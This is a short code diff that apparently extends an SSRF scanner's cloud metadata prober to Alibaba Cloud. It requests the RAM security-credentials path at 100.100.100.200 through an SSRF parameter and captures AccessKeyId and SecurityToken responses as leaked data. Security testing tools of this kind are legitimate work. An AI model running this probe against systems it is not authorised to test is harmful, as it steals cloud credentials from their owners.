@@ -2,7 +2,7 @@ import type { RequestCoordinator } from '../shared/request-coordinator';
 import type { HttpRequest, HttpResponse } from '../shared/types/common';
 
 export interface CloudMetadataResult {
-  provider: 'aws' | 'gcp' | 'azure' | 'ecs' | 'k8s' | 'unknown';
+  provider: 'aws' | 'gcp' | 'azure' | 'alibaba' | 'ecs' | 'k8s' | 'unknown';
   accessible: boolean;
   leaked_data: string | null;
   evidence: HttpResponse | null;
@@ -101,6 +101,21 @@ export class CloudMetadataProber {
         accessible: true,
         leaked_data: ecs_resp.body.slice(0, 500),
         evidence: ecs_resp,
+      });
+    }
+
+    // Alibaba Cloud (ECS) 메타데이터 — 100.100.100.200
+    const ali_resp = await this.probe_url(
+      ssrf_base,
+      url_param,
+      'http://100.100.100.200/latest/meta-data/ram/security-credentials/',
+    );
+    if (ali_resp && /AccessKeyId|SecurityToken|instance-id|region-id/i.test(ali_resp.body)) {
+      results.push({
+        provider: 'alibaba',
+        accessible: true,
+        leaked_data: ali_resp.body.slice(0, 500),
+        evidence: ali_resp,
       });
     }
 
